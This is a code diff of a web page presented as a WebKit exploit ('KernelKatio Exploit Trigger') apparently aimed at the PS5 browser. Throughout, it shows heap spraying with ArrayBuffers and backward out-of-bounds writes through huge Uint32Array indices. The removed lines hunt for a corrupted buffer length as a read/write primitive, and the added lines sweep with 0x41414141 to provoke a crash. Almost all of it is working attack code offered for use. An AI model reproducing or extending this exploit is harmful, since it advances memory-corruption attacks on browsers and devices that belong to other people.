@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>KernelKatio WebKit Exploit v6.6 (Sweeper)</title>
+    <title>KernelKatio WebKit Exploit v6.7 (Crash Sweeper)</title>
     <style>
         body { background-color: #000; color: #0f0; font-family: monospace; padding: 20px; }
         #status { margin-top: 10px; font-size: 1.2em; color: #ff0; }
@@ -12,7 +12,7 @@
     </style>
 </head>
 <body onload="init()">
-    <h1 style="color: #f00;">KernelKatio Exploit Trigger v6.6</h1>
+    <h1 style="color: #f00;">KernelKatio Exploit Trigger v6.7</h1>
     <div id="status">Status: Initialization...</div>
     <div id="log">System Log initialized...</div>
 
@@ -37,60 +37,46 @@
             const TARGET_SIZE = sizeParam ? parseInt(sizeParam) : 4096; 
             
             statusEl.textContent = `Status: Testing with Size: ${TARGET_SIZE}`;
-            uiLog(`--- BACKWARD SWEEPER v6.6 (Size: ${TARGET_SIZE}) ---`);
+            uiLog(`--- CRASH SWEEPER v6.7 (Size: ${TARGET_SIZE}) ---`);
 
             try {
-                // 1. Heap Spray: Wir füllen den Speicher mit 2000 ArrayBuffers
+                // 1. Etwas Heap Grooming
                 let spray = [];
-                for (let i = 0; i < 2000; i++) {
+                for (let i = 0; i < 1000; i++) {
                     spray.push(new ArrayBuffer(TARGET_SIZE));
                 }
-                uiLog(`Phase 1: Sprayed 2000 ArrayBuffers of size ${TARGET_SIZE}.`);
+                uiLog(`Phase 1: Sprayed 1000 ArrayBuffers.`);
 
                 // 2. Der verwundbare Buffer
                 let vulnBuffer = new ArrayBuffer(TARGET_SIZE);
                 let vulnView32 = new Uint32Array(vulnBuffer);
                 
-                uiLog("Phase 2: Sweeping backwards (-4 to -2048 bytes)...");
+                uiLog("Phase 2: Sweeping backwards with 0x41414141...");
 
-                let corrupted = false;
-
-                // 3. Die Schleife: Wir schreiben 0xFFFFFFFF rückwärts
-                for (let offset = 1; offset <= 512; offset++) {
-                    // Index berechnen: 0xFFFFFFFF ist -1 (also -4 Bytes)
+                // 3. Wir sweepen bis -4096 Bytes (1024 Elemente)
+                for (let offset = 1; offset <= 1024; offset++) {
                     let hugeIndex = 0xFFFFFFFF - (offset - 1);
                     
+                    // Wenn wir alle 100 Schritte loggen, sehen wir, dass es lebt
+                    if (offset % 100 === 0) {
+                        uiLog(`Sweeping at offset -${offset * 4} bytes...`);
+                    }
+
                     try {
-                        vulnView32[hugeIndex] = 0xFFFFFFFF; 
+                        // Wir schreiben 0x41414141 (AAAA). Wenn das auf einen Pointer trifft, crasht es.
+                        vulnView32[hugeIndex] = 0x41414141; 
                     } catch (e) {
-                        uiLog(`Write blocked/failed at offset -${offset * 4} bytes.`, true);
+                        uiLog(`Write failed at -${offset * 4} bytes: ${e.message}`, true);
                         break;
                     }
-
-                    // 4. Check: Wurde ein ArrayBuffer getroffen?
-                    for (let i = 0; i < spray.length; i++) {
-                        let len = spray[i].byteLength;
-                        
-                        // Wenn die Länge nicht mehr TARGET_SIZE ist, haben wir den Header getroffen!
-                        if (len !== TARGET_SIZE) {
-                            uiLog(`!!! [LENGTH-CORRUPTED] !!!`, true);
-                            uiLog(`Hit at backward offset: -${offset * 4} bytes!`, true);
-                            uiLog(`Corrupted ArrayBuffer index: ${i} | New Length: ${len}`, true);
-                            statusEl.textContent = `Status: EXPLOIT SUCCESS! R/W Primitive acquired.`;
-                            corrupted = true;
-                            return; // Stop!
-                        }
-                    }
                 }
 
-                if (!corrupted) {
-                    uiLog(`Sweep complete. No corruption detected at size ${TARGET_SIZE}.`, false);
-                    statusEl.textContent = `Status: Failed at size ${TARGET_SIZE} (No corruption).`;
-                }
+                uiLog(`Sweep complete. The PS5 did NOT crash.`, true);
+                statusEl.textContent = `Status: No crash. Size ${TARGET_SIZE} is a dead zone.`;
 
             } catch (e) {
                 const errMsg = (e && e.message) ? e.message : String(e);
-                uiLog(`CRITICAL ERROR (Possible Crash/Hit): ${errMsg}`, true);
+                uiLog(`CRITICAL ERROR: ${errMsg}`, true);
                 statusEl.textContent = `Status: EXPLOIT FAILED (${errMsg})`;
             }
         }
